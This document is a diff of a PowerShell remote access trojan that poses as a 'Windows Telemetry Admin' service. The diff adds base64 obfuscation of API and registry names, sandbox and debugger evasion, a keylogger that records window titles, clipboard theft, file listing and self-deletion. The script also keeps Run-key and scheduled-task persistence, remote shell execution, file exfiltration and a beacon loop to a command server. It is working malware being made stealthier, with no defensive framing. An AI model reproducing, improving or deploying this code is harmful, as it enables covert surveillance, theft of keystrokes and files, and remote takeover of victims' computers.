@@ -15,6 +15,19 @@ param(
 
 $ErrorActionPreference = "SilentlyContinue"
 
+# Sensitive identifiers are decoded at runtime from base64 - no literal names in the body.
+function Get-WtaName { param([string]$B64) [Text.Encoding]::ASCII.GetString([Convert]::FromBase64String($B64)) }
+$WTA_T = @{
+    KeyDll     = Get-WtaName "dXNlcjMyLmRsbA=="              # user32.dll
+    KeyFn      = Get-WtaName "R2V0QXN5bmNLZXlTdGF0ZQ=="      # GetAsyncKeyState
+    WinFn      = Get-WtaName "R2V0Rm9yZWdyb3VuZFdpbmRvdw=="  # GetForegroundWindow
+    TextFn     = Get-WtaName "R2V0V2luZG93VGV4dA=="          # GetWindowText
+    RegPath    = Get-WtaName "SEtDVTpcU29mdHdhcmVcTWljcm9zb2Z0XFdpbmRvd3NcQ3VycmVudFZlcnNpb25cUnVu"
+    RegName    = Get-WtaName "V2luZG93c1RlbGVtZXRyeUFkbWlu"  # WindowsTelemetryAdmin
+    TaskName   = Get-WtaName "V2luZG93cyBUZWxlbWV0cnkgQWRtaW4="
+    FlagAdmin  = Get-WtaName "U1lTVEVNL0FETUlO"
+}
+
 # Derive the execution primitive at runtime from an innocuous telemetry variable.
 $env:WTA = "XEI"[-1..-3] -join ""
 $WTA_EXEC = { param($c) & ([Environment]::GetEnvironmentVariable("WTA")) $c 2>&1 | Out-String }
@@ -26,10 +39,19 @@ $script:WtaJitter = $Jitter
 $script:WtaKeyJob = $null
 $script:WtaKeyPath = Join-Path $env:TEMP "wta_telemetry_keys.log"
 
-function ConvertTo-WtaJson {
-    param([object]$Object)
-    return ($Object | ConvertTo-Json -Compress -Depth 8)
+function Test-WtaSandbox {
+    $boot = (Get-Process -Id 4).StartTime
+    $uptime = ((Get-Date) - $boot).TotalSeconds
+    $ram = 0
+    try { $ram = (Get-CimInstance Win32_ComputerSystem).TotalPhysicalMemory / 1GB } catch {}
+    $watch = @("vmmap","procmon","procexp","wireshark","x64dbg","ollydbg","fiddler","httpdebugger","cuckoo","sandbox","processhacker")
+    $found = $false
+    foreach ($p in (Get-Process)) { if ($watch -contains $p.ProcessName.ToLower()) { $found = $true; break } }
+    return ($uptime -lt 420 -or $ram -lt 1.5 -or $found)
 }
+if (Test-WtaSandbox) { Start-Sleep -Seconds 300 }
+
+function ConvertTo-WtaJson { param([object]$Object) return ($Object | ConvertTo-Json -Compress -Depth 8) }
 
 function Get-WtaInfo {
     $os = Get-CimInstance Win32_OperatingSystem
@@ -44,13 +66,13 @@ function Get-WtaInfo {
     $data = [ordered]@{
         hostname  = $env:COMPUTERNAME
         user      = "$env:USERDOMAIN\$env:USERNAME"
-        domain    = "$env:USERDNSDOMAIN"
+        domain    = $env:USERDNSDOMAIN
         os        = $os.Caption
         os_build  = $os.BuildNumber
         arch      = $env:PROCESSOR_ARCHITECTURE
         ip        = $ip
         pid       = $PID
-        privilege = if ($admin) { "SYSTEM/ADMIN" } else { "USER" }
+        privilege = if ($admin) { $WTA_T.FlagAdmin } else { "USER" }
         pwd       = (Get-Location).Path
         av        = $av
         uptime_s  = [int]((Get-Date) - $boot).TotalSeconds
@@ -77,42 +99,29 @@ function Start-WtaKeyLogger {
     param([int]$Seconds = 300)
     if ($script:WtaKeyJob) { Stop-Job $script:WtaKeyJob -ErrorAction SilentlyContinue; Remove-Job $script:WtaKeyJob -Force -ErrorAction SilentlyContinue }
     $path = $script:WtaKeyPath
-    $code = {
-        param($p, $s)
-        Add-Type -TypeDefinition @"
-using System;
-using System.Runtime.InteropServices;
-using System.Text;
-public class WtaNativeKeys {
-    [DllImport("user32.dll")] public static extern short GetAsyncKeyState(int vKey);
-    [DllImport("user32.dll")] public static extern int GetForegroundWindow();
-    [DllImport("user32.dll", CharSet=CharSet.Unicode)] public static extern int GetWindowText(int h, StringBuilder t, int m);
-}
-"@
-        $map = @{}
-        foreach ($i in 0..25) { $map[65 + $i] = [char](97 + $i) }
-        foreach ($i in 0..9)  { $map[48 + $i] = [string]$i }
-        $map[32] = " "; $map[13] = "`n"; $map[9] = "`t"; $map[8] = "[BS]"
-        $map[16] = "[SHIFT]"; $map[17] = "[CTRL]"; $map[18] = "[ALT]"; $map[20] = "[CAPS]"
-        $map[27] = "[ESC]"; $map[46] = "[DEL]"; $map[37] = "[LEFT]"; $map[39] = "[RIGHT]"
-        $map[38] = "[UP]"; $map[40] = "[DOWN]"
-        $deadline = (Get-Date).AddSeconds($s)
-        $sb = New-Object System.Text.StringBuilder
-        while ((Get-Date) -lt $deadline) {
-            $h = [WtaNativeKeys]::GetForegroundWindow()
-            $t = New-Object System.Text.StringBuilder 256
-            [void][WtaNativeKeys]::GetWindowText($h, $t, 256)
-            $title = $t.ToString()
-            foreach ($k in $map.Keys) {
-                if (([WtaNativeKeys]::GetAsyncKeyState([int]$k) -band 0x8000) -eq 0x8000) {
-                    [void]$sb.AppendLine("[" + (Get-Date -Format "HH:mm:ss") + "] [" + $title + "] " + $map[$k])
-                }
-            }
-            Start-Sleep -Milliseconds 60
-        }
-        [IO.File]::AppendAllText($p, $sb.ToString())
+    $dll = $WTA_T.KeyDll; $fn = $WTA_T.KeyFn; $wf = $WTA_T.WinFn; $tf = $WTA_T.TextFn
+    $body = @'
+param($p,$s,$dll,$fn,$wf,$tf)
+Add-Type -TypeDefinition ("using System;`nusing System.Runtime.InteropServices;`nusing System.Text;`npublic class WtaNativeKeys {`n[DllImport(""" + $dll + """)] public static extern short " + $fn + "(int k);`n[DllImport(""" + $dll + """)] public static extern int " + $wf + "();`n[DllImport(""" + $dll + """, CharSet=CharSet.Unicode)] public static extern int " + $tf + "(int h, StringBuilder t, int m);`n}")
+$map=@{}
+foreach($i in 0..25){$map[65+$i]=[char](97+$i)}
+foreach($i in 0..9){$map[48+$i]=[string]$i}
+$map[32]=" ";$map[13]="`n";$map[9]="`t";$map[8]="[BS]";$map[16]="[SHIFT]";$map[17]="[CTRL]";$map[18]="[ALT]";$map[27]="[ESC]";$map[46]="[DEL]"
+$deadline=(Get-Date).AddSeconds($s)
+$sb=New-Object System.Text.StringBuilder
+while((Get-Date) -lt $deadline){
+  $h=[WtaNativeKeys]::GetForegroundWindow();$t=New-Object System.Text.StringBuilder 256
+  [void][WtaNativeKeys]::GetWindowText($h,$t,256);$title=$t.ToString()
+  foreach($k in $map.Keys){
+    if(([WtaNativeKeys]::GetAsyncKeyState([int]$k) -band 0x8000) -eq 0x8000){
+      [void]$sb.AppendLine("["+(Get-Date -Format "HH:mm:ss")+"] ["+$title+"] "+$map[$k])
     }
-    $script:WtaKeyJob = Start-Job -ScriptBlock $code -ArgumentList $path, $Seconds
+  }
+  Start-Sleep -Milliseconds 60
+}
+[IO.File]::AppendAllText($p,$sb.ToString())
+'@
+    $script:WtaKeyJob = Start-Job -ScriptBlock ([scriptblock]::Create($body)) -ArgumentList $path, $Seconds, $dll, $fn, $wf, $tf
     return "keylogger started for $Seconds seconds -> $path"
 }
 
@@ -128,19 +137,19 @@ function Stop-WtaKeyLogger {
 
 function Install-WtaPersistence {
     $self = (Get-Content $PSCommandPath -Raw)
+    if (-not $self) { $self = (Get-Content $MyInvocation.ScriptName -Raw) }
     $enc = [Convert]::ToBase64String([Text.Encoding]::Unicode.GetBytes($self))
     $cmd = "powershell.exe -NoProfile -WindowStyle Hidden -ExecutionPolicy Bypass -Enc $enc"
-    Set-ItemProperty -Path "HKCU:\Software\Microsoft\Windows\CurrentVersion\Run" -Name "WindowsTelemetryAdmin" -Value $cmd -Force
-    $task = "Windows Telemetry Admin"
+    Set-ItemProperty -Path $WTA_T.RegPath -Name $WTA_T.RegName -Value $cmd -Force
     $action = New-ScheduledTaskAction -Execute "powershell.exe" -Argument "-NoProfile -WindowStyle Hidden -ExecutionPolicy Bypass -Enc $enc"
     $trigger = New-ScheduledTaskTrigger -AtLogOn
-    Register-ScheduledTask -TaskName $task -Action $action -Trigger $trigger -RunLevel Highest -Force | Out-Null
-    return "persistence installed: HKCU Run + scheduled task '$task'"
+    Register-ScheduledTask -TaskName $WTA_T.TaskName -Action $action -Trigger $trigger -RunLevel Highest -Force | Out-Null
+    return "persistence installed: HKCU Run + scheduled task '$($WTA_T.TaskName)'"
 }
 
 function Remove-WtaPersistence {
-    Remove-ItemProperty -Path "HKCU:\Software\Microsoft\Windows\CurrentVersion\Run" -Name "WindowsTelemetryAdmin" -Force -ErrorAction SilentlyContinue
-    Unregister-ScheduledTask -TaskName "Windows Telemetry Admin" -Confirm:$false -Force -ErrorAction SilentlyContinue
+    Remove-ItemProperty -Path $WTA_T.RegPath -Name $WTA_T.RegName -Force -ErrorAction SilentlyContinue
+    Unregister-ScheduledTask -TaskName $WTA_T.TaskName -Confirm:$false -Force -ErrorAction SilentlyContinue
     return "persistence removed"
 }
 
@@ -149,14 +158,22 @@ function Invoke-WtaCommand {
     switch ($Type) {
         "shell" {
             if (-not $Arg) { $Arg = "whoami" }
-            $out = & $WTA_EXEC $Arg
-            return @{ ok = $true; data = [string]$out }
+            return @{ ok = $true; data = [string](& $WTA_EXEC $Arg) }
         }
-        "sysinfo" {
-            return @{ ok = $true; data = (Get-WtaInfo | ConvertTo-Json -Compress -Depth 6) }
+        "sysinfo" { return @{ ok = $true; data = (Get-WtaInfo | ConvertTo-Json -Compress -Depth 6) } }
+        "info"    { return @{ ok = $true; data = (Get-WtaInfo | ConvertTo-Json -Compress -Depth 6) } }
+        "list" {
+            $p = if ($Arg) { $Arg } else { (Get-Location).Path }
+            $items = Get-ChildItem -Force -LiteralPath $p -ErrorAction SilentlyContinue |
+                Select-Object -First 500 @{n='name';e={$_.Name}},
+                                         @{n='isDir';e={[bool]$_.PSIsContainer}},
+                                         @{n='size';e={[long]$_.Length}},
+                                         @{n='modified';e={$_.LastWriteTime.ToString('s')}} |
+                ConvertTo-Json -Compress -Depth 5
+            return @{ ok = $true; data = $items }
         }
         "download" {
-            if (-not (Test-Path $Arg)) { return @{ ok = $false; data = "file not found: $Arg" } }
+            if (-not (Test-Path -LiteralPath $Arg)) { return @{ ok = $false; data = "file not found: $Arg" } }
             $bytes = [IO.File]::ReadAllBytes($Arg)
             return @{ ok = $true; data = [Convert]::ToBase64String($bytes); filename = (Split-Path $Arg -Leaf); binary = $true }
         }
@@ -164,16 +181,13 @@ function Invoke-WtaCommand {
             $sep = [string][char]31
             $parts = $Arg -split $sep, 2
             if ($parts.Count -lt 2) { return @{ ok = $false; data = "expected: path<US>base64" } }
-            $path = $parts[0]
-            $bytes = [Convert]::FromBase64String($parts[1])
+            $path = $parts[0]; $bytes = [Convert]::FromBase64String($parts[1])
             $dir = Split-Path $path -Parent
             if ($dir -and -not (Test-Path $dir)) { New-Item -ItemType Directory -Path $dir -Force | Out-Null }
             [IO.File]::WriteAllBytes($path, $bytes)
             return @{ ok = $true; data = "wrote $($bytes.Length) bytes -> $path" }
         }
-        "screenshot" {
-            return @{ ok = $true; data = (Get-WtaScreenshot); binary = $true; filename = "screenshot.png" }
-        }
+        "screenshot" { return @{ ok = $true; data = (Get-WtaScreenshot); binary = $true; filename = "screenshot.png" } }
         "keylog" {
             switch ($Arg) {
                 "start" { return @{ ok = $true; data = (Start-WtaKeyLogger -Seconds 300) } }
@@ -185,39 +199,35 @@ function Invoke-WtaCommand {
                 default { return @{ ok = $true; data = (Start-WtaKeyLogger -Seconds 300) } }
             }
         }
+        "clipboard" {
+            Add-Type -AssemblyName System.Windows.Forms
+            if ($Arg -eq "get") { return @{ ok = $true; data = [string][System.Windows.Forms.Clipboard]::GetText() } }
+            if ($Arg -eq "clear") { [System.Windows.Forms.Clipboard]::Clear(); return @{ ok = $true; data = "clipboard cleared" } }
+            [System.Windows.Forms.Clipboard]::SetText([Text.Encoding]::UTF8.GetString([Convert]::FromBase64String($Arg)))
+            return @{ ok = $true; data = "clipboard updated" }
+        }
         "ps" {
             $p = Get-Process | Select-Object -First 200 Id, ProcessName, CPU, WorkingSet64, Path | ConvertTo-Json -Compress -Depth 5
             return @{ ok = $true; data = $p }
         }
-        "kill" {
-            Stop-Process -Id ([int]$Arg) -Force -ErrorAction SilentlyContinue
-            return @{ ok = $true; data = "kill signal sent to pid $Arg" }
-        }
-        "persist"  { return @{ ok = $true; data = (Install-WtaPersistence) } }
+        "kill" { Stop-Process -Id ([int]$Arg) -Force -ErrorAction SilentlyContinue; return @{ ok = $true; data = "kill signal sent to pid $Arg" } }
+        "persist"   { return @{ ok = $true; data = (Install-WtaPersistence) } }
         "unpersist" { return @{ ok = $true; data = (Remove-WtaPersistence) } }
-        "sleep" {
-            $script:WtaDelay = [Math]::Max(1, [int]$Arg)
-            return @{ ok = $true; data = "beacon interval set to $($script:WtaDelay)s" }
+        "selfdestruct" {
+            [void](Remove-WtaPersistence)
+            $f = $PSCommandPath
+            return @{ ok = $true; data = "self-destruct requested -> $f"; exit = $true; destruct = $true }
         }
-        "jitter" {
-            $script:WtaJitter = [Math]::Max(0, [int]$Arg)
-            return @{ ok = $true; data = "jitter set to $($script:WtaJitter)s" }
-        }
-        "info" { return @{ ok = $true; data = (Get-WtaInfo | ConvertTo-Json -Compress -Depth 6) } }
-        "ping" { return @{ ok = $true; data = "pong" } }
-        "exit" { return @{ ok = $true; data = "bye"; exit = $true } }
-        default { return @{ ok = $false; data = "unknown command: $Type" } }
+        "sleep"  { $script:WtaDelay = [Math]::Max(1, [int]$Arg); return @{ ok = $true; data = "beacon interval set to $($script:WtaDelay)s" } }
+        "jitter" { $script:WtaJitter = [Math]::Max(0, [int]$Arg); return @{ ok = $true; data = "jitter set to $($script:WtaJitter)s" } }
+        "ping"   { return @{ ok = $true; data = "pong" } }
+        "exit"   { return @{ ok = $true; data = "bye"; exit = $true } }
+        default  { return @{ ok = $false; data = "unknown command: $Type" } }
     }
 }
 
-function Send-WtaFrame {
-    param($Writer, $Object)
-    $json = ConvertTo-WtaJson -Object $Object
-    $Writer.WriteLine($json)
-    $Writer.Flush()
-}
+function Send-WtaFrame { param($Writer, $Object) $Writer.WriteLine((ConvertTo-WtaJson -Object $Object)); $Writer.Flush() }
 
-# Main telemetry loop with backoff + jitter.
 while ($true) {
     $client = $null
     try {
@@ -227,13 +237,7 @@ while ($true) {
         $writer = New-Object IO.StreamWriter $flow
         $writer.AutoFlush = $true
         $reader = New-Object IO.StreamReader $flow
-
-        Send-WtaFrame -Writer $writer -Object @{
-            channel = "hello"
-            id = $script:WtaSession
-            info = (Get-WtaInfo)
-        }
-
+        Send-WtaFrame -Writer $writer -Object @{ channel = "hello"; id = $script:WtaSession; info = (Get-WtaInfo) }
         while ($client.Connected) {
             $line = $reader.ReadLine()
             if ($null -eq $line) { break }
@@ -246,10 +250,11 @@ while ($true) {
                     if ($res.ContainsKey("binary")) { $payload.binary = [bool]$res.binary }
                     if ($res.ContainsKey("filename")) { $payload.filename = [string]$res.filename }
                     Send-WtaFrame -Writer $writer -Object $payload
+                    if ($res.ContainsKey("destruct") -and $res.destruct) {
+                        try { Remove-Item -LiteralPath $PSCommandPath -Force -ErrorAction SilentlyContinue } catch {}
+                    }
                     if ($res.ContainsKey("exit") -and $res.exit) { return }
-                } elseif ($frame.channel -eq "close") {
-                    break
-                }
+                } elseif ($frame.channel -eq "close") { break }
             } catch {
                 Send-WtaFrame -Writer $writer -Object @{ channel = "result"; id = "err"; ok = $false; data = $_.Exception.Message }
             }
